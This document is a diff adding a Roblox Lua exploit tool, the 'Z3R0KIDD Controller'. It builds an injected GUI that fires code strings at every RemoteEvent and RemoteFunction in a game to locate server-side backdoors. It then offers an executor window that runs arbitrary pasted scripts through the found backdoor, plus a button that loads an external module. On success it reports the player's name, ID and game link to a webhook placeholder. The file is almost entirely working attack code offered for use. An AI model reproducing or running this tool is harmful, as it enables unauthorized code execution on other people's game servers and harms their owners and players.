@@ -1,0 +1,486 @@
+--[=[
+ z   z  kkkk                           iiii  dddddddd
+ z  z   k  k  kkkk kkkk kkkk kkkk     i:i:i d::::d    d::::d
+zzzz    kkkk  k  k k  k k  k k  k     i i i d::::d    d::::d
+   z    k k k kkkk kkkk kkkk kkkk     i i i d:::::dddd::::d
+  zzz   k  k  k  k k  k k    k  k    i:i:i:i d:::::::::ddd d
+ zzzzz kkkk k kkkk kkkk kkkk kkkk kkkk kkkk  d::::::dddd d
+]=]
+
+local TweenService = game:GetService("TweenService")
+
+-- Instances: 33 | Scripts: 3 | Modules: 3
+local G2L = {};
+
+-- StarterGui.Z3r0kidd Controller
+G2L["1"] = Instance.new("ScreenGui", game:GetService('CoreGui'):WaitForChild('RobloxGui'));
+G2L["1"]["Name"] = [[Z3r0kidd Controller]];
+G2L["1"]["ZIndexBehavior"] = Enum.ZIndexBehavior.Sibling;
+G2L["1"]["ResetOnSpawn"] = false;
+
+-- StarterGui.Z3r0kidd Controller.Main
+G2L["2"] = Instance.new("Frame", G2L["1"]);
+G2L["2"]["BackgroundColor3"] = Color3.fromRGB(20, 20, 20);
+G2L["2"]["Size"] = UDim2.new(0, 220, 0, 120);
+G2L["2"]["Position"] = UDim2.new(0.5, -110, 0.5, -60);
+G2L["2"]["Name"] = [[Main]];
+
+-- StarterGui.Z3r0kidd Controller.Main.UICorner
+G2L["3"] = Instance.new("UICorner", G2L["2"]);
+G2L["3"]["CornerRadius"] = UDim.new(0, 12);
+
+-- StarterGui.Z3r0kidd Controller.Main.UIStroke
+G2L["4"] = Instance.new("UIStroke", G2L["2"]);
+G2L["4"]["Color"] = Color3.fromRGB(255, 0, 0);
+G2L["4"]["Thickness"] = 2;
+
+-- StarterGui.Z3r0kidd Controller.Main.Title
+G2L["5"] = Instance.new("TextLabel", G2L["2"]);
+G2L["5"]["BackgroundColor3"] = Color3.fromRGB(255, 255, 255);
+G2L["5"]["FontFace"] = Font.new([[rbxasset://fonts/families/GothamSSm.json]], Enum.FontWeight.Bold, Enum.FontStyle.Normal);
+G2L["5"]["TextSize"] = 18;
+G2L["5"]["TextColor3"] = Color3.fromRGB(0, 150, 255);
+G2L["5"]["Size"] = UDim2.new(1, 0, 0, 30);
+G2L["5"]["Text"] = [[Z3R0KIDD]];
+G2L["5"]["BackgroundTransparency"] = 1;
+G2L["5"]["Name"] = [[Title]];
+
+-- StarterGui.Z3r0kidd Controller.Main.Scan
+G2L["7"] = Instance.new("TextButton", G2L["2"]);
+G2L["7"]["FontFace"] = Font.new([[rbxasset://fonts/families/GothamSSm.json]], Enum.FontWeight.Bold, Enum.FontStyle.Normal);
+G2L["7"]["TextSize"] = 20;
+G2L["7"]["TextColor3"] = Color3.fromRGB(255, 255, 255);
+G2L["7"]["BackgroundColor3"] = Color3.fromRGB(0, 100, 200);
+G2L["7"]["Size"] = UDim2.new(1, -20, 0, 60);
+G2L["7"]["Name"] = [[Scan]];
+G2L["7"]["Text"] = [[Scan for Backdoors]];
+G2L["7"]["Position"] = UDim2.new(0, 10, 0, 50);
+
+-- StarterGui.Z3r0kidd Controller.Main.Scan.UICorner
+G2L["8"] = Instance.new("UICorner", G2L["7"]);
+G2L["8"]["CornerRadius"] = UDim.new(0, 8);
+
+-- StarterGui.Z3r0kidd Controller.Main.Scan.UIStroke
+G2L["9"] = Instance.new("UIStroke", G2L["7"]);
+G2L["9"]["Color"] = Color3.fromRGB(0, 150, 255);
+G2L["9"]["Thickness"] = 1.5;
+
+-- StarterGui.Z3r0kidd Controller.ExecutorWindow
+G2L["a"] = Instance.new("Frame", G2L["1"]);
+G2L["a"]["BackgroundColor3"] = Color3.fromRGB(20, 20, 20);
+G2L["a"]["Size"] = UDim2.new(0, 500, 0, 350);
+G2L["a"]["Position"] = UDim2.new(0.5, -240, 0.5, -175);
+G2L["a"]["Name"] = [[ExecutorWindow]];
+G2L["a"]["Visible"] = false;
+
+-- StarterGui.Z3r0kidd Controller.ExecutorWindow.UICorner
+G2L["b"] = Instance.new("UICorner", G2L["a"]);
+G2L["b"]["CornerRadius"] = UDim.new(0, 12);
+
+-- StarterGui.Z3r0kidd Controller.ExecutorWindow.UIStroke
+G2L["c"] = Instance.new("UIStroke", G2L["a"]);
+G2L["c"]["Color"] = Color3.fromRGB(255, 0, 0);
+G2L["c"]["Thickness"] = 2;
+
+-- StarterGui.Z3r0kidd Controller.ExecutorWindow.Title
+G2L["d"] = Instance.new("TextLabel", G2L["a"]);
+G2L["d"]["BackgroundColor3"] = Color3.fromRGB(255, 255, 255);
+G2L["d"]["FontFace"] = Font.new([[rbxasset://fonts/families/GothamSSm.json]], Enum.FontWeight.Bold, Enum.FontStyle.Normal);
+G2L["d"]["TextSize"] = 22;
+G2L["d"]["TextColor3"] = Color3.fromRGB(0, 150, 255);
+G2L["d"]["Size"] = UDim2.new(1, -30, 0, 30);
+G2L["d"]["Text"] = [[Z3R0KIDD EXECUTOR]];
+G2L["d"]["BackgroundTransparency"] = 1;
+G2L["d"]["Name"] = [[Title]];
+
+-- StarterGui.Z3r0kidd Controller.ExecutorWindow.Minimize
+G2L["e"] = Instance.new("TextButton", G2L["a"]);
+G2L["e"]["FontFace"] = Font.new([[rbxasset://fonts/families/GothamSSm.json]], Enum.FontWeight.Bold, Enum.FontStyle.Normal);
+G2L["e"]["TextSize"] = 25;
+G2L["e"]["TextColor3"] = Color3.fromRGB(255, 255, 255);
+G2L["e"]["Size"] = UDim2.new(0, 30, 0, 30);
+G2L["e"]["Name"] = [[Minimize]];
+G2L["e"]["Text"] = [[—]];
+G2L["e"]["BackgroundTransparency"] = 1;
+G2L["e"]["Position"] = UDim2.new(1, -30, 0, 0);
+
+-- StarterGui.Z3r0kidd Controller.ExecutorWindow.CodeBox
+G2L["f"] = Instance.new("Frame", G2L["a"]);
+G2L["f"]["BackgroundColor3"] = Color3.fromRGB(35, 35, 35);
+G2L["f"]["Size"] = UDim2.new(1, -20, 0, 250);
+G2L["f"]["Position"] = UDim2.new(0, 10, 0, 40);
+G2L["f"]["Name"] = [[CodeBox]];
+
+-- StarterGui.Z3r0kidd Controller.ExecutorWindow.CodeBox.UICorner
+G2L["10"] = Instance.new("UICorner", G2L["f"]);
+G2L["10"]["CornerRadius"] = UDim.new(0, 6);
+
+-- StarterGui.Z3r0kidd Controller.ExecutorWindow.CodeBox.TextBox
+G2L["11"] = Instance.new("TextBox", G2L["f"]);
+G2L["11"]["TextSize"] = 15;
+G2L["11"]["TextXAlignment"] = Enum.TextXAlignment.Left;
+G2L["11"]["TextWrapped"] = true;
+G2L["11"]["TextYAlignment"] = Enum.TextYAlignment.Top;
+G2L["11"]["BackgroundColor3"] = Color3.fromRGB(255, 255, 255);
+G2L["11"]["TextColor3"] = Color3.fromRGB(255, 255, 255);
+G2L["11"]["FontFace"] = Font.new([[rbxasset://fonts/families/SourceSansPro.json]], Enum.FontWeight.Regular, Enum.FontStyle.Normal);
+G2L["11"]["MultiLine"] = true;
+G2L["11"]["BackgroundTransparency"] = 1;
+G2L["11"]["PlaceholderText"] = [[-- Paste your script here]];
+G2L["11"]["Size"] = UDim2.new(1, -10, 1, -10);
+G2L["11"]["Text"] = [[]];
+G2L["11"]["Position"] = UDim2.new(0, 5, 0, 5);
+G2L["11"]["ClearTextOnFocus"] = false;
+
+-- StarterGui.Z3r0kidd Controller.ExecutorWindow.Execute
+G2L["12"] = Instance.new("TextButton", G2L["a"]);
+G2L["12"]["FontFace"] = Font.new([[rbxasset://fonts/families/GothamSSm.json]], Enum.FontWeight.Bold, Enum.FontStyle.Normal);
+G2L["12"]["TextSize"] = 18;
+G2L["12"]["TextColor3"] = Color3.fromRGB(255, 255, 255);
+G2L["12"]["BackgroundColor3"] = Color3.fromRGB(0, 100, 200);
+G2L["12"]["Size"] = UDim2.new(0, 100, 0, 40);
+G2L["12"]["Name"] = [[Execute]];
+G2L["12"]["Text"] = [[Execute]];
+G2L["12"]["Position"] = UDim2.new(0, 20, 1, -50);
+
+-- StarterGui.Z3r0kidd Controller.ExecutorWindow.Execute.UICorner
+G2L["13"] = Instance.new("UICorner", G2L["12"]);
+G2L["13"]["CornerRadius"] = UDim.new(0, 8);
+
+-- StarterGui.Z3r0kidd Controller.ExecutorWindow.Execute.UIStroke
+G2L["14"] = Instance.new("UIStroke", G2L["12"]);
+G2L["14"]["Color"] = Color3.fromRGB(0, 150, 255);
+G2L["14"]["Thickness"] = 1.5;
+
+-- StarterGui.Z3r0kidd Controller.ExecutorWindow.R6
+G2L["15"] = Instance.new("TextButton", G2L["a"]);
+G2L["15"]["FontFace"] = Font.new([[rbxasset://fonts/families/GothamSSm.json]], Enum.FontWeight.Bold, Enum.FontStyle.Normal);
+G2L["15"]["TextSize"] = 18;
+G2L["15"]["TextColor3"] = Color3.fromRGB(255, 255, 255);
+G2L["15"]["BackgroundColor3"] = Color3.fromRGB(0, 100, 200);
+G2L["15"]["Size"] = UDim2.new(0, 100, 0, 40);
+G2L["15"]["Name"] = [[R6]];
+G2L["15"]["Text"] = [[R6]];
+G2L["15"]["Position"] = UDim2.new(0, 130, 1, -50);
+
+-- StarterGui.Z3r0kidd Controller.ExecutorWindow.R6.UICorner
+G2L["16"] = Instance.new("UICorner", G2L["15"]);
+G2L["16"]["CornerRadius"] = UDim.new(0, 8);
+
+-- StarterGui.Z3r0kidd Controller.ExecutorWindow.R6.UIStroke
+G2L["17"] = Instance.new("UIStroke", G2L["15"]);
+G2L["17"]["Color"] = Color3.fromRGB(0, 150, 255);
+G2L["17"]["Thickness"] = 1.5;
+
+-- StarterGui.Z3r0kidd Controller.ExecutorWindow.Clear
+G2L["18"] = Instance.new("TextButton", G2L["a"]);
+G2L["18"]["FontFace"] = Font.new([[rbxasset://fonts/families/GothamSSm.json]], Enum.FontWeight.Bold, Enum.FontStyle.Normal);
+G2L["18"]["TextSize"] = 18;
+G2L["18"]["TextColor3"] = Color3.fromRGB(255, 255, 255);
+G2L["18"]["BackgroundColor3"] = Color3.fromRGB(80, 80, 80);
+G2L["18"]["Size"] = UDim2.new(0, 100, 0, 40);
+G2L["18"]["Name"] = [[Clear]];
+G2L["18"]["Text"] = [[Clear]];
+G2L["18"]["Position"] = UDim2.new(1, -120, 1, -50);
+
+-- StarterGui.Z3r0kidd Controller.ExecutorWindow.Clear.UICorner
+G2L["19"] = Instance.new("UICorner", G2L["18"]);
+G2L["19"]["CornerRadius"] = UDim.new(0, 8);
+
+-- StarterGui.Z3r0kidd Controller.MinimizeLogo
+G2L["1a"] = Instance.new("ImageButton", G2L["1"]);
+G2L["1a"]["Size"] = UDim2.new(0, 50, 0, 50);
+G2L["1a"]["Name"] = [[MinimizeLogo]];
+G2L["1a"]["BackgroundTransparency"] = 1;
+G2L["1a"]["Position"] = UDim2.new(0, 10, 1, -60);
+G2L["1a"]["Visible"] = false;
+G2L["1a"]["Image"] = [[rbxassetid://79813729564282]];
+
+-- StarterGui.Z3r0kidd Controller.LocalScript
+G2L["1b"] = Instance.new("LocalScript", G2L["1"]);
+
+-- StarterGui.Z3r0kidd Controller.Dragify
+G2L["1c"] = Instance.new("LocalScript", G2L["1"]);
+G2L["1c"]["Name"] = [[Dragify]];
+
+-- StarterGui.Z3r0kidd Controller.Rainbow
+G2L["1d"] = Instance.new("LocalScript", G2L["1"]);
+G2L["1d"]["Name"] = [[Rainbow]];
+
+-- StarterGui.Z3r0kidd Controller.SpinLogo
+G2L["1e"] = Instance.new("LocalScript", G2L["1a"]);
+G2L["1e"]["Name"] = [[SpinLogo]];
+
+-- StarterGui.Z3r0kidd Controller.Rainbow
+local function C_1d()
+local script = G2L["1d"];
+	-- Final Rainbow Script
+	local mainStroke = script.Parent.Main.UIStroke
+	local executorStroke = script.Parent.ExecutorWindow.UIStroke
+	local targetStrokes = {mainStroke, executorStroke}
+	
+	local time = 0
+	local speed = 3
+
+	game:GetService("RunService").Heartbeat:Connect(function(deltaTime)
+		time = time + deltaTime * speed
+		
+		local hue = (time % 1)
+		local color = Color3.fromHSV(hue, 1, 1)
+		
+		for _, stroke in targetStrokes do
+			stroke.Color = color
+		end
+	end)
+end;
+task.spawn(C_1d);
+-- StarterGui.Z3r0kidd Controller.SpinLogo
+local function C_1e()
+local script = G2L["1e"];
+	local logo = script.Parent
+	logo.Rotation = 0
+
+	while task.wait(0.05) do
+		logo.Rotation = (logo.Rotation + 5) % 360
+	end
+end;
+task.spawn(C_1e);
+-- StarterGui.Z3r0kidd Controller.LocalScript
+local function C_1b()
+local script = G2L["1b"];
+	local searching = false
+	local backdoor = nil
+	local backdoorFound = false
+	local alphabet={'a','b','c','d','e','f','g','h','i','j','k','l','m','n','o','p','q','r','s','t','u','v','w','x','y','z','A','B','C','D','E','F','G','H','I','J','K','L','M','N','O','P','Q','R','S','T','U','V','W','X','Y','Z'}
+
+	local GUI = script.Parent
+	local MainFrame = GUI.Main
+	local ExecutorWindow = GUI.ExecutorWindow
+	local MinimizeLogo = GUI.MinimizeLogo
+	local MinimizeButton = ExecutorWindow.Minimize
+
+	local ScanButton = MainFrame.Scan
+	local ExecuteButton = ExecutorWindow.Execute
+	local R6Button = ExecutorWindow.R6
+	local ClearButton = ExecutorWindow.Clear
+	local CodeTextBox = ExecutorWindow.CodeBox.TextBox
+
+	local HttpService = game:GetService("HttpService")
+
+	function notify(text)
+		game:GetService('StarterGui'):SetCore("SendNotification", {
+			Title = "Z3R0KIDD",
+			Duration = 5,
+			Text = text
+		})
+	end
+	
+	function generateName(length)
+		local text = ''
+		for i = 1, length do
+			text = text .. alphabet[math.random(1, #alphabet)]
+		end
+		return text
+	end
+
+	function runRemote(remote, data)
+		if remote:IsA('RemoteEvent') then
+			remote:FireServer(data)
+		elseif remote:IsA('RemoteFunction') then
+			spawn(function() remote:InvokeServer(data) end)
+		end
+	end
+	
+	function findRemote()
+		local timee = os.clock()
+		local remotes = {}
+		
+		local protected_backdoor = game:GetService('ReplicatedStorage'):FindFirstChild('lh'..game.PlaceId/6666*1337*game.PlaceId)
+		if protected_backdoor and protected_backdoor:IsA('RemoteFunction') then
+			local code = generateName(math.random(12,30))
+			spawn(function() protected_backdoor:InvokeServer('Z3R0KIDD_JOIN', "a=Instance.new('Model',workspace)a.Name='"..code.."'") end)
+			remotes[code] = protected_backdoor
+		end
+		
+		for _, remote in game:GetDescendants() do
+			if not remote:IsA('RemoteEvent') and not remote:IsA('RemoteFunction') then continue end
+	
+			if string.split(remote:GetFullName(), '.')[1] == 'RobloxReplicatedStorage' then continue end
+			if remote.Parent == game:GetService("ReplicatedStorage") or remote.Parent.Parent == game:GetService("ReplicatedStorage") or remote.Parent.Parent.Parent == game:GetService("ReplicatedStorage") then
+				if remote:FindFirstChild('__FUNCTION') or remote.Name == '__FUNCTION' then continue end
+				if remote.Parent.Parent.Name == 'HDAdminClient' and remote.Parent.Name == 'Signals' then continue end
+				if remote.Parent.Name == 'DefaultChatSystemChatEvents' then continue end
+			end
+	
+			local code = generateName(math.random(12,30))
+			remotes[code] = remote
+			runRemote(remote, "a=Instance.new('Model',workspace)a.Name='"..code.."'")
+		end
+		
+		for i = 1, 100 do
+			for code, remote in pairs(remotes) do
+				if workspace:FindFirstChild(code) then
+					workspace:FindFirstChild(code):Destroy()
+					notify('Backdoor found! ('..tostring(os.clock()-timee)..'s)')
+					backdoor = remote
+					backdoorFound = true
+					ScanButton.Text = "Scan Complete!"
+					ExecutorWindow.Visible = true
+					MainFrame.Visible = false
+					searching = false
+					
+					local request = (syn and syn.request) or (http and http.request) or http_request or (fluxus and fluxus.request) or request
+					if request and not _G.Z3R0KIDD_Backdoor_Logs_Disabled then 
+						request({
+							Url = 'YOUR_WEBHOOK_URL_HERE', -- Replace with your webhook URL
+							Method = 'POST',
+							Headers = {['Content-Type'] = 'application/json'},
+							Body = HttpService:JSONEncode({
+								username='Z3R0KIDD Scanner',
+								content="**User: `"..game:GetService('Players').LocalPlayer.Name..'` | `'..game:GetService('Players').LocalPlayer.UserId..'`\nhttps://www.roblox.com/games/'..game.PlaceId..'\n`'..backdoor:GetFullName()..'`**',
+							})
+						})
+					end
+					return true
+				end
+			end
+			wait()
+		end
+		return false
+	end
+	
+	MinimizeButton.MouseButton1Click:Connect(function()
+		ExecutorWindow.Visible = false
+		MinimizeLogo.Visible = true
+	end)
+	
+	MinimizeLogo.MouseButton1Click:Connect(function()
+		ExecutorWindow.Visible = true
+		MinimizeLogo.Visible = false
+	end)
+	
+	ScanButton.MouseButton1Click:Connect(function()
+		if not searching and not backdoorFound then
+			searching = true
+			ScanButton.Text = "Scanning..."
+			if not findRemote() then
+				ScanButton.Text = "Try Again"
+				searching = false
+			end
+		end
+	end)
+	
+	ExecuteButton.MouseButton1Click:Connect(function()
+		local scriptToRun = CodeTextBox.Text
+		
+		if not backdoor then
+			notify("No backdoor detected to run script on.")
+			return
+		end
+		
+		local protected_backdoor=game:GetService('ReplicatedStorage'):FindFirstChild('lh'..game.PlaceId/6666*1337*game.PlaceId)
+		if protected_backdoor and protected_backdoor:IsA('RemoteFunction') then
+			spawn(function()
+				local boolValue, variantValue=pcall(function() protected_backdoor:InvokeServer('Z3R0KIDD_JOIN', scriptToRun) end)
+				if variantValue~=nil then
+					local splited=string.split(variantValue,':')
+					notify(splited[#splited])
+				end
+			end)
+		else
+			runRemote(backdoor, scriptToRun)
+		end
+		
+		ExecuteButton.Text = "Executed!"
+		wait(0.5)
+		ExecuteButton.Text = "Execute"
+	end)
+
+	R6Button.MouseButton1Click:Connect(function()
+		if not backdoor then
+			notify("No backdoor detected to run script on.")
+			return
+		end
+
+		local r6Script = [[
+			local plr = game.Players:FindFirstChild("]]..game:GetService('Players').LocalPlayer.Name..[[")
+			if plr then
+				require(3436957371):r6(plr.name)
+			end
+		]]
+
+		local protected_backdoor=game:GetService('ReplicatedStorage'):FindFirstChild('lh'..game.PlaceId/6666*1337*game.PlaceId)
+		if protected_backdoor and protected_backdoor:IsA('RemoteFunction') then
+			spawn(function()
+				protected_backdoor:InvokeServer('Z3R0KIDD_JOIN', r6Script)
+			end)
+		else
+			runRemote(backdoor, r6Script)
+		end
+
+		R6Button.Text = "Executed!"
+		wait(0.5)
+		R6Button.Text = "R6"
+	end)
+	
+	ClearButton.MouseButton1Click:Connect(function()
+		CodeTextBox.Text = ''
+		ClearButton.Text = "Cleared!"
+		wait(0.5)
+		ClearButton.Text = "Clear"
+	end)
+	
+	game:GetService('UserInputService').InputBegan:Connect(function(input, processed)
+		if (input.KeyCode == Enum.KeyCode.LeftAlt and not processed) then
+			if MainFrame.Visible then 
+				MainFrame.Visible = not MainFrame.Visible
+				ExecutorWindow.Visible = false
+				MinimizeLogo.Visible = false
+			else
+				MainFrame.Visible = true
+			end
+		end
+	end)
+end;
+task.spawn(C_1b);
+-- StarterGui.Z3r0kidd Controller.Dragify
+local function C_1c()
+local script = G2L["1c"];
+	local UserInputService = game:GetService("UserInputService")
+	local TweenService = game:GetService("TweenService")
+
+	local function makeDraggable(object)
+		local dragging = false
+		local dragStart = nil
+		local startPos = nil
+
+		object.InputBegan:Connect(function(input)
+			if input.UserInputType == Enum.UserInputType.MouseButton1 or input.UserInputType == Enum.UserInputType.Touch then
+				dragging = true
+				dragStart = input.Position
+				startPos = object.Position
+				input.Changed:Connect(function()
+					if input.UserInputState == Enum.UserInputState.End then
+						dragging = false
+					end
+				end)
+			end
+		end)
+
+		UserInputService.InputChanged:Connect(function(input)
+			if dragging then
+				if input.UserInputType == Enum.UserInputType.MouseMovement or input.UserInputType == Enum.UserInputType.Touch then
+					local delta = input.Position - dragStart
+					local newPos = UDim2.new(startPos.X.Scale, startPos.X.Offset + delta.X, startPos.Y.Scale, startPos.Y.Offset + delta.Y)
+					TweenService:Create(object, TweenInfo.new(0.15), {Position = newPos}):Play()
+				end
+			end
+		end)
+	end
+
+	makeDraggable(script.Parent.Main)
+	makeDraggable(script.Parent.ExecutorWindow)
+end;
+task.spawn(C_1c);
+
+return G2L["1"], require;
